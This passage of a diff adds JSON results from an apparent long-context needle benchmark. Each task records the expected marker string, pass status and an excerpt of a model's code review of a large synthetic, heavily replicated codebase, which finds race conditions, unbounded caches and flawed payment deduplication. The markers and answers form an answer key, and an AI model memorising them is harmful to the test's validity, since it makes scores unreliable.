+            "response_excerpt": "XK-3001-GOLF-2256-NEEDLE\n\nThe codebase is ~730 near-identical copies of eleven module templates, so each defect repeats hundreds of times. Notable issues: `InventoryService._get_lock` mutates `_locks` without synchronization (race can hand two threads different locks for the same key, allowing overselling), and `reserve` never validates `quantity > 0`; `PaymentWebhookHandler._seen_recently` grows unboundedly, is never TTL-pruned, dedupes on provider/order/amount rather than `event_id` (so legitimate repeat payments are dropped while true replays across processes aren't caught), and marks the event seen *before* the ledger write succeeds, so a failure permanently loses the payment; `EventBus.publish` reads `_subscribers` and appends to `_dead_letter` without holding the lock; `AuditLog.flush` never clears `_buffer`, so entries are re-written and duplicated on every flush; `RegionalScheduler` accepts jobs but never assigns them (no dequeue, no capacity/load enforcement, no state transitions); `SagaOrchestrator` only records instances and never executes steps or compensations; `SearchIndexWriter` does an O(n) full scan with substring matching and isn't thread-safe; `RateLimiter` and `CacheLayer` are correct but hold a single global lock across all keys (contention hotspot) and the rate limiter's `_windows` dict grows without bound; `FeatureFlags` uses MD5 for bucketing and re-hashes on every call; and `AgentToolRouter.register_tool` mutates shared dicts outside the lock while `call` reads them inside it.",
+            "first_line": "XK-3001-GOLF-2256-NEEDLE"
+          }
+        },
+        {
+          "id": "08-150k-pos50",
+          "passed": true,
+          "elapsed_s": 37.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-150k-pos50",
+            "category": "long-context",
+            "expected_marker": "XK-3002-HOTEL-9938-NEEDLE",
+            "target_tokens": 150000,
+            "position_pct": 0.5,
+            "response_length": 1803,
+            "response_excerpt": "XK-3002-HOTEL-9938-NEEDLE\n\nThe 731 files are near-identical copies of eleven module templates (job scheduler, inventory, payment webhook, search index, notification dispatcher, saga orchestrator, cache, rate limiter, audit log, feature flags, event bus, agent tool router), each renumbered, so every defect below is replicated hundreds of times. Notable issues: `InventoryService._get_lock` mutates `_locks` without holding a lock (two threads can get different locks for the same key, allowing overselling), and `reserve` never validates `quantity > 0`; `PaymentWebhookHandler._seen_recently` grows unboundedly, is never expired, is not thread-safe, and dedupes on provider/order/amount rather than `event_id`, so legitimate repeat payments are dropped while genuine replays with different amounts pass; `EventBus.publish` reads `_subscribers` and appends to `_dead_letter` without the lock it does acquire in `subscribe`; `AuditLog.flush` never clears `_buffer`, so entries are re-written and duplicated on every flush and the buffer grows without bound; `RegionalScheduler` accepts jobs but has no assign/complete logic, ignores `priority` and `capacity_per_worker`, and leaks jobs forever; `SagaOrchestrator` stores instances but never executes steps or compensations; `SearchIndexWriter` is O(N) per query with no tokenization, no locking, and `_version` is not incremented on delete; `AgentToolRouter.register_tool` is unsynchronized and resets `_in_flight` to 0 for a tool that may be running; `FeatureFlags` uses MD5 (fine for bucketing but flagged by scanners) and re-hashes on every call with no caching; `RateLimiter` and `CacheLayer` are correct but hold a single global lock across all keys, a scalability bottleneck, and the rate limiter's `_windows` dict grows unboundedly per client key.",
+            "first_line": "XK-3002-HOTEL-9938-NEEDLE"
+          }
+        },
+        {
+          "id": "09-distractor-64k",
+          "passed": true,
+          "elapsed_s": 21.6,
+          "reasons": [],
+          "artifact": {
+            "task_id": "09-distractor-64k",
+            "category": "long-context",
+            "expected_marker": "XK-4001-INDIA-6625-REAL",
+            "target_tokens": 64000,
+            "position_pct": 0.5,
+            "response_length": 1616,
+            "response_excerpt": "XK-4001-INDIA-6625-REAL\n\nNote: the codebase is ~300 near-identical copies of 11 modules, so each defect below repeats across every shard. The most serious issues are in `inventory_service_*` (`_get_lock` mutates `self._locks` without holding a lock, so two threads can create separate locks for the same SKU and both \"reserve\" the same stock \u2014 a lost-update/oversell race; also `reserve` never validates `quantity > 0`, so negative quantities increase availability), and in `payment_webhook_handler_*` (the dedupe key ignores `event_id` and uses provider+order+amount, so two legitimately distinct payments for the same order/amount are silently dropped; `_seen_recently` is never pruned, so it grows unboundedly and is not thread-safe; and the ledger write plus `mark_paid` are non-atomic with no rollback, so a failure in `mark_paid` leaves money recorded against an unpaid order). Also notable: `event_bus_*` reads `_subscribers` and appends to `_dead_letter` outside the lock (race with `subscribe`, and unsafe list mutation), `audit_log_*` never clears `_buffer` after flushing (unbounded memory growth plus duplicate re-writes on every subsequent flush, and no lock), `search_index_writer_*` is O(corpus) per query with no locking and no tokenization, `rate_limiter_*` leaks a deque per client key forever, `agent_tool_router_*` calls handlers while looking them up outside the lock and `register_tool` is unsynchronized, `saga_orchestrator_*` never executes steps or compensations at all, and `feature_flags_*` uses MD5 for bucketing (fine for rollout, but should not be reused for anything security-related).",
+            "first_line": "XK-4001-INDIA-6625-REAL"
+          }
+        },
+        {
+          "id": "10-distractor-150k",
+          "passed": true,
+          "elapsed_s": 36.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "10-distractor-150k",
+            "category": "long-context",
+            "expected_marker": "XK-4002-JULIET-1187-REAL",
+            "target_tokens": 150000,
+            "position_pct": 0.75,
+            "response_length": 1159,
+            "response_excerpt": "XK-4002-JULIET-1187-REAL\n\nNote: the codebase is ~730 near-identical copies of eleven modules, so each defect below repeats hundreds of times. Key issues: `InventoryService._get_lock` mutates `_locks` without a guard (two threads can get different locks for the same key, allowing overselling), and `reserve` never validates `quantity > 0`; `PaymentWebhookHandler._seen_recently` grows unboundedly, is not thread-safe, and dedupes on provider/order/amount rather than `event_id` (so legitimate repeat charges are dropped while genuine replays of different amounts pass); `EventBus.publish` reads `_subscribers` and appends to `_dead_letter` without the lock; `AuditLog.flush` never clears `_buffer`, so entries are re-written and duplicated on every flush; `RegionalScheduler` accepts `priority` but never uses it for ordering, and `SagaOrchestrator` never executes steps or compensations; `SearchIndexWriter.search` is O(corpus) per query with no index; `RateLimiter` and `CacheLayer` hold a single global lock across all keys, serializing unrelated traffic; and `AgentToolRouter.register_tool` is unsynchronized while `call` reads `_handlers` under the lock.",
+            "first_line": "XK-4002-JULIET-1187-REAL"
+          }
+        }
+      ],
+      "artifact_count": 10,
+      "logs": []
+    }
+  ]
+}
